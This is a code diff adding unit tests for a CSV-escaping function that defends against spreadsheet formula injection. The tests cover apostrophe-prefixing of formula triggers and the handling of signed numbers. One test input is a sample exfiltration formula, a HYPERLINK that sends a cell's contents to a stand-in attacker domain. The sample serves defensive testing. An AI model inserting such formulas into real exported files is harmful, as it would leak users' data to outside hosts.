@@ -37,6 +37,36 @@ describe('escapeCsvCell', () => {
     expect(escapeCsvCell('Line 1\nLine 2')).toBe('"Line 1\nLine 2"')
     expect(escapeCsvCell('Line 1\r\nLine 2')).toBe('"Line 1\r\nLine 2"')
   })
+
+  describe('spreadsheet formula injection (#764)', () => {
+    it.each(['=1+1', '+1+1', '-1+1', '@SUM(A1:A2)', '\tcmd', '\rcmd'])(
+      'prefixes %p with an apostrophe so it renders as text',
+      (formulaLikeText) => {
+        expect(escapeCsvCell(formulaLikeText)).toMatch(/^"?'/)
+      },
+    )
+
+    it('neutralises the formula first, then applies RFC 4180 quoting', () => {
+      expect(escapeCsvCell('=HYPERLINK("https://evil.example/?"&A2,"Open")')).toBe(
+        '"\'=HYPERLINK(""https://evil.example/?""&A2,""Open"")"',
+      )
+    })
+
+    it('keeps signed plain numbers passed as strings numeric', () => {
+      expect(escapeCsvCell('-5.00')).toBe('-5.00')
+      expect(escapeCsvCell('+12')).toBe('+12')
+      expect(escapeCsvCell('49.99')).toBe('49.99')
+    })
+
+    it('leaves numbers passed as numbers untouched, including negatives', () => {
+      expect(escapeCsvCell(-5)).toBe('-5')
+      expect(escapeCsvCell(-0.5)).toBe('-0.5')
+    })
+
+    it('does not touch text that only contains a trigger character later on', () => {
+      expect(escapeCsvCell('Jane-Doe = admin')).toBe('Jane-Doe = admin')
+    })
+  })
 })
 
 describe('buildCsvRow', () => {
